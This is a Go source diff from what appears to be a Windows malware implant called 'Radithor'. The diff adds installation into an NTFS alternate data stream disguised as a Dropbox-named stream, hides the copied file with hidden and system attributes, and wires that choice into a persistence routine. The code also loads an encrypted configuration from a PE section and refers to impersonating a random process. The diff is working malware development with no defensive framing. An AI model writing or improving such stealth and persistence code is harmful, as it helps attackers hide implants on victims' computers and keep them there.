@@ -1,6 +1,7 @@
 package main
 
 import (
+	"fmt"
 	"os"
 	"path/filepath"
 	"strconv"
@@ -109,8 +110,21 @@ func setup(savedState patch.SavedState) {
 	var installedToAds bool
 	var useRandomNameProcPid uint32
 
-	if useAds && strings.Contains(adsPath, ":") {
-		newFileName = adsPath
+	if useAds {
+		if adsPath == "" || !strings.Contains(adsPath, ":") {
+			var adsBasePath string
+
+			if store.IsElevated {
+				adsBasePath = "%SYSTEMROOT%"
+			} else {
+				adsBasePath = "%USERPROFILE%\\AppData"
+			}
+
+			newFileName = fmt.Sprintf("%s:com.dropbox.ignored", adsBasePath)
+		} else {
+			newFileName = adsPath
+		}
+
 		installedToAds = true
 	}
 
@@ -165,8 +179,15 @@ func setup(savedState patch.SavedState) {
 
 	err := utils.CopyFile(store.ExecPath, newInstallPath)
 	if err != nil {
-		core.LogError("[setup] failed to copy file to new install path - %v", err)
+		core.LogError("[setup] failed to copy file to new install path (%s) - %v", newInstallPath, err)
 		os.Exit(0)
+	}
+
+	if config.GetConfigAny[bool](store.HIDE_RADITHOR_FILE) {
+		windows.SetFileAttributes(
+			windows.StringToUTF16Ptr(newInstallPath),
+			windows.FILE_ATTRIBUTE_HIDDEN|windows.FILE_ATTRIBUTE_SYSTEM,
+		)
 	}
 
 	if useRandomNameProcPid != 0 {
@@ -208,14 +229,8 @@ afterImpersonateRandomProc:
 		os.Exit(0)
 	}
 
+	persistence.InstallForAds = installedToAds
 	persistence.Persist(newInstallPath)
-
-	if config.GetConfigAny[bool](store.HIDE_RADITHOR_FILE) {
-		windows.SetFileAttributes(
-			windows.StringToUTF16Ptr(newInstallPath),
-			windows.FILE_ATTRIBUTE_HIDDEN|windows.FILE_ATTRIBUTE_SYSTEM,
-		)
-	}
 
 	err = core.RemoveMutex()
 	if err != nil {
@@ -375,13 +390,11 @@ func initConfig() error {
 		return err
 	}
 
-	rawConfigHash, decryptedConfigData, err := config.GetAndDecryptConfig(
+	decryptedConfigData, err := config.GetAndDecryptConfig(
 		store.ExecPath,
 		shared.RADITHOR_CONFIG_PE_SECTION_NAME,
 		encryptionKeys.ConfigKey[:],
 	)
-
-	core.LogInfo("[initConfig] raw config hash: %x", rawConfigHash)
 
 	err = config.RegisterConfig(decryptedConfigData)
 	if err != nil {
